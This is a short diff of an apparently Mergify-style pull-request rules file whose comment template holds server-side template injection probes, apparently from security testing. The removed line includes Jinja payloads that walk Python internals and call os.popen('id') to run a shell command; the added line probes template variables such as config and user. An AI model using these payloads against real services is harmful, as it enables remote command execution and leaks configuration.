@@ -4,6 +4,7 @@ pull_request_rules:
       - base=main
     actions:
       comment:
-        message: "MHG20921 A={{ 7*7 }} B={{ config }} C={{ env }} D={{ title.__class__ }} E={{ ''.__class__.__base__.__subclasses__() }} F={{ self.__init__.__globals__ }} G={{ title.__init__.__globals__['os'].popen('id').read() }}"
+        comment_on_event: opened
+        message: "MHG20921 R1={{ 7*7 }} R2={{ title }} R3={{ user }} R4={{ config }} R5={{ author }} R6={{ source_branch }}"
       queue:
         name: default
